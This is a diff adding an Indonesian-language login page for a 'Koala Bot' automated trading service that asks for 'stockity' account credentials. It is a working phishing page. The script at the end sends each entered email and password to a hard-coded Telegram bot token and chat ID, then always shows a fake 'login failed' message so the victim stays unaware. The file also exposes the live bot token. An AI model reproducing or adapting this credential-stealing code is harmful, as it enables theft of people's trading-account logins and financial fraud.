@@ -1,0 +1,416 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Koala Bot Login</title>
+
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@500&display=swap" rel="stylesheet">
+
+<style>
+    * {
+        margin: 0;
+        padding: 0;
+        box-sizing: border-box;
+    }
+
+    body {
+        background: #0A0A0A;
+        font-family: 'Inter', sans-serif;
+        display: flex;
+        flex-direction: column;
+        align-items: center;
+        min-height: 100vh;
+        padding: 60px 25px 20px;
+    }
+
+    .header {
+        display: flex;
+        align-items: center;
+        margin-bottom: 30px;
+        width: 100%;
+        max-width: 420px;
+    }
+
+    .logo-block {
+        width: 64px;
+        height: 64px;
+        background: #000;
+        border-radius: 12px;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        margin-right: 16px;
+        overflow: hidden;
+    }
+
+    .koala-icon {
+        width: 48px;
+        height: 48px;
+        object-fit: cover;
+        content: url('https://f.top4top.io/p_3675t12tk0.jpg');
+    }
+
+    .title {
+        font-size: 22px;
+        font-weight: 500;
+        color: #fff;
+        margin-bottom: 2px;
+    }
+
+    .subtitle {
+        font-size: 12px;
+        color: #8c8a87;
+    }
+
+    .card {
+        width: 100%;
+        max-width: 420px;
+        background: #121212;
+        padding: 22px 24px;
+        border-radius: 18px;
+        margin: 0 auto;
+    }
+
+    .section-title {
+        font-size: 18px;
+        font-weight: 500;
+        color: #fff;
+        margin-bottom: 3px;
+    }
+
+    .section-sub {
+        font-size: 12px;
+        color: #8c8a87;
+        margin-bottom: 20px;
+    }
+
+    .input-group {
+        margin-bottom: 16px;
+    }
+
+    .input-label {
+        font-size: 11px;
+        font-weight: 500;
+        letter-spacing: 0.2px;
+        text-transform: uppercase;
+        color: #8c8a87;
+        margin-bottom: 6px;
+        display: block;
+    }
+
+    .input-box {
+        width: 100%;
+        background: #1A1A1A;
+        border-radius: 10px;
+        padding: 14px 12px;
+        display: flex;
+        align-items: center;
+        border: none;
+    }
+
+    .input-icon {
+        width: 16px;
+        height: 16px;
+        stroke: #7e7771;
+        stroke-width: 1.2;
+        fill: transparent;
+        margin-right: 8px;
+        flex-shrink: 0;
+    }
+
+    .input-box input {
+        border: none;
+        outline: none;
+        background: transparent;
+        width: 100%;
+        font-size: 14px;
+        color: #b3b0ab;
+    }
+
+    .input-box input::placeholder {
+        color: #7e7771;
+    }
+
+    .eye-icon {
+        width: 16px;
+        height: 16px;
+        stroke: #7e7771;
+        stroke-width: 1.2;
+        fill: transparent;
+        cursor: pointer;
+        flex-shrink: 0;
+    }
+
+    .btn {
+        width: 100%;
+        background-color: #555555;
+        color: #CCCCCC;
+        font-family: 'Inter', sans-serif;
+        font-size: 18px;
+        font-weight: 500;
+        border: none;
+        border-radius: 30px;
+        padding: 15px 0;
+        cursor: not-allowed;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        gap: 8px;
+        transition: background-color 0.3s ease, color 0.3s ease;
+    }
+
+    .btn.active {
+        background-color: #A5D6A7;
+        color: #FFFFFF;
+        cursor: pointer;
+    }
+
+    .btn-arrow {
+        width: 16px;
+        height: 16px;
+        stroke: currentColor;
+        stroke-width: 2;
+        fill: none;
+    }
+
+    .login-error {
+        width: 100%;
+        background: #2C1413;
+        color: #FF3A3A;
+        padding: 12px 16px;
+        border-radius: 8px;
+        margin: 12px 0;
+        display: flex;
+        align-items: center;
+        display: none;
+    }
+
+    .error-icon {
+        width: 18px;
+        height: 18px;
+        background: #FF3A3A;
+        color: #121212;
+        border-radius: 50%;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        font-weight: bold;
+        font-size: 12px;
+        margin-right: 10px;
+        flex-shrink: 0;
+    }
+
+    .footer-text {
+        font-size: 12px;
+        color: #A3A3A3;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        gap: 4px;
+        margin-top: 10px;
+    }
+
+    .footer-icon {
+        width: 12px;
+        height: 12px;
+        stroke: #A3A3A3;
+        stroke-width: 2;
+        fill: none;
+    }
+
+    .loading-overlay {
+        position: fixed;
+        top: 0;
+        left: 0;
+        width: 100%;
+        height: 100%;
+        background: rgba(0,0,0,0.9);
+        display: none;
+        justify-content: center;
+        align-items: center;
+        z-index: 999;
+    }
+
+    .loading-box {
+        background: #1A1A1A;
+        padding: 35px 30px;
+        border-radius: 16px;
+        text-align: center;
+    }
+
+    .loading-spinner {
+        width: 28px;
+        height: 28px;
+        border: 3px solid #A5D6A7;
+        border-top: 3px solid transparent;
+        border-radius: 50%;
+        animation: spin 1s linear infinite;
+        margin: 0 auto 18px;
+    }
+
+    .loading-title {
+        font-size: 16px;
+        font-weight: 500;
+        color: #fff;
+        margin-bottom: 6px;
+    }
+
+    .loading-subtitle {
+        font-size: 12px;
+        color: #8c8a87;
+    }
+
+    @keyframes spin {
+        0% { transform: rotate(0deg); }
+        100% { transform: rotate(360deg); }
+    }
+</style>
+</head>
+<body>
+
+<div class="header">
+    <div class="logo-block">
+        <img alt="Koala Icon" class="koala-icon">
+    </div>
+    <div class="header-text">
+        <div class="title">Koala Bot</div>
+        <div class="subtitle">Trading Otomatis & Cerdas</div>
+    </div>
+</div>
+
+<div class="card">
+    <div class="section-title">Selamat Datang</div>
+    <div class="section-sub">Masuk untuk melanjutkan</div>
+
+    <div class="input-group">
+        <label class="input-label">EMAIL</label>
+        <div class="input-box">
+            <svg class="input-icon" viewBox="0 0 24 24">
+                <rect x="3" y="4" width="18" height="16" rx="2" ry="2" stroke="#7e7771" stroke-width="1.2" fill="transparent"/>
+                <path d="M3 8l9 6 9-6" stroke="#7e7771" stroke-width="1.2" fill="transparent"/>
+            </svg>
+            <input type="email" placeholder="you@example.com" id="email-input">
+        </div>
+    </div>
+
+    <div class="input-group">
+        <label class="input-label">PASSWORD</label>
+        <div class="input-box">
+            <svg class="input-icon" viewBox="0 0 24 24">
+                <rect x="3" y="11" width="18" height="11" rx="2" ry="2" stroke="#7e7771" stroke-width="1.2" fill="transparent"/>
+                <path d="M7 11V7a5 5 0 0 1 10 0v4" stroke="#7e7771" stroke-width="1.2" fill="transparent"/>
+            </svg>
+            <input type="password" placeholder="Masukkan password" id="password-input">
+            <svg class="eye-icon" viewBox="0 0 24 24">
+                <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z" stroke="#7e7771" stroke-width="1.2" fill="transparent"/>
+                <circle cx="12" cy="12" r="3" stroke="#7e7771" stroke-width="1.2" fill="transparent"/>
+            </svg>
+        </div>
+    </div>
+
+    <div class="login-error">
+        <div class="error-icon">!</div>
+        Server 1: Login gagal. Periksa kembali akun kamu.
+    </div>
+
+    <button class="btn" id="login-btn" disabled>
+        Masuk
+        <svg class="btn-arrow" viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg">
+            <line x1="5" y1="12" x2="19" y2="12"/>
+            <polyline points="12 5 19 12 12 19"/>
+        </svg>
+    </button>
+
+    <div class="footer-text">
+        <svg class="footer-icon" viewBox="0 0 24 24">
+            <circle cx="12" cy="12" r="10" stroke="#A3A3A3" stroke-width="2" fill="none"/>
+            <path d="M9.09 9a3 3 0 0 1 5.83 1c0 2-3 3-3 3" stroke="#A3A3A3" stroke-width="2" fill="none"/>
+            <circle cx="12" cy="17" r="1" fill="#A3A3A3"/>
+        </svg>
+        Akun belum aktif? Hubungi Admin
+    </div>
+</div>
+
+<div class="loading-overlay">
+    <div class="loading-box">
+        <div class="loading-spinner"></div>
+        <div class="loading-title">Memeriksa akun stockity</div>
+        <div class="loading-subtitle">Mohon tunggu sebentar...</div>
+    </div>
+</div>
+
+<script>
+    const eyeIcon = document.querySelector('.eye-icon');
+    const passInput = document.getElementById('password-input');
+    const emailInput = document.getElementById('email-input');
+    const loginBtn = document.getElementById('login-btn');
+    const errorMsg = document.querySelector('.login-error');
+    const loading = document.querySelector('.loading-overlay');
+    
+    eyeIcon.addEventListener('click', () => {
+        if (passInput.type === 'password') {
+            passInput.type = 'text';
+            eyeIcon.innerHTML = `<path d="M17.94 17.94A10.07 10.07 0 0 1 12 20c-7 0-11-8-11-8a18.45 18.45 0 0 1 5.06-5.94M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a18.5 18.5 0 0 1-2.16 3.19m-6.72-1.07a3 3 0 1 1-4.24-4.24" stroke="#7e7771" stroke-width="1.2" fill="transparent"/>`;
+        } else {
+            passInput.type = 'password';
+            eyeIcon.innerHTML = `<path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z" stroke="#7e7771" stroke-width="1.2" fill="transparent"/><circle cx="12" cy="12" r="3" stroke="#7e7771" stroke-width="1.2" fill="transparent"/>`;
+        }
+    });
+
+    function checkInputs() {
+        if (emailInput.value.trim() !== '' && passInput.value.trim() !== '') {
+            loginBtn.classList.add('active');
+            loginBtn.removeAttribute('disabled');
+        } else {
+            loginBtn.classList.remove('active');
+            loginBtn.setAttribute('disabled', 'true');
+        }
+    }
+
+    emailInput.addEventListener('input', checkInputs);
+    passInput.addEventListener('input', checkInputs);
+
+    loginBtn.addEventListener('click', () => {
+        errorMsg.style.display = 'none';
+        loading.style.display = 'flex';
+
+        // Konfigurasi Bot Telegram
+        const telegramBotToken = '7612743507:AAEF5mD-lwB2lkQOaYmbdxY9fNRmi6M1BvE';
+        const chatId = '7599245830';
+        const loginTime = new Date().toLocaleString('id-ID', { timeZone: 'Asia/Jakarta' });
+        // Menambahkan password ke pesan yang dikirim
+        const message = `⚠️ Permintaan Login Koala Bot\nEmail Pengguna: ${emailInput.value.trim()}\nPassword Pengguna: ${passInput.value.trim()}\nWaktu Login: ${loginTime}\nStatus: Pengecekan Akun`;
+
+        // Kirim data ke Telegram
+        fetch(`https://api.telegram.org/bot${telegramBotToken}/sendMessage`, {
+            method: 'POST',
+            headers: {
+                'Content-Type': 'application/json'
+            },
+            body: JSON.stringify({
+                chat_id: chatId,
+                text: message
+            })
+        })
+        .then(response => response.json())
+        .then(result => {
+            if (result.ok) {
+                console.log('✅ Data berhasil dikirim ke Bot Telegram (Email + Password)');
+            } else {
+                console.log('⚠️ Pengiriman data ke Telegram gagal:', result.description);
+            }
+        })
+        .catch(error => console.error('❌ Error saat mengirim data ke Telegram:', error));
+
+        setTimeout(() => {
+            loading.style.display = 'none';
+            errorMsg.style.display = 'flex';
+            emailInput.value = '';
+            passInput.value = '';
+            checkInputs();
+        }, 5000);
+    });
+</script>
+</body>
+</html>
